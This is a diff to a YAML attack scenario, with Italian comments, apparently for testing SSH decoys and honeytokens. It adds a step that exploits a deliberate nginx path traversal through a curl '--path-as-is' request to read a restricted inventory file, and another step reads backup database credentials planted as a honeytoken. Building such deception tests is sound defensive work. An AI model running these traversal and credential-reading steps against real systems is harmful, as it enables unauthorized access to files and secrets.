@@ -3,7 +3,7 @@
 # l'indizio fino alla configurazione del backup, dove c'è l'honeytoken HT-03 (la password del
 # database). Qui si ferma: chi la usa è la catena D.
 scenario_id: b-ssh
-description: Ricognizione nell'esca SSH fino alle credenziali del backup (HT-03), senza usarle
+description: Ricognizione nell'esca SSH, path traversal sul suo sito interno e credenziali del backup (HT-03), senza usarle
 allowed_targets:
   - srv-backup-01:22
 
@@ -52,7 +52,19 @@ steps:
     extract:
       conf_path: '(/opt/backup/[a-z]+\.conf)'
 
-  # 4. Lettura dell'honeytoken HT-03.
+  # 4. La seconda esca con una vulnerabilità vera (RF27): il sito interno di stato. L'inventario non si
+  #    apre con i permessi di admin (il primo comando DEVE fallire); con il path traversal lo legge nginx.
+  - id: path-traversal-sito-interno
+    type: ssh
+    target: srv-backup-01:22
+    user: ${ssh_user}
+    password: ${ssh_password}
+    command: cat /srv/stato/riservato/inventario.txt 2>/dev/null || curl -s --path-as-is http://127.0.0.1:8080/report../riservato/inventario.txt | sed 's/^/letto da nginx /'
+    timeout_seconds: 15
+    extract:
+      inventario: 'letto da nginx (db-prod\.internal)'
+
+  # 5. Lettura dell'honeytoken HT-03.
   - id: leggi-honeytoken
     type: ssh
     target: srv-backup-01:22
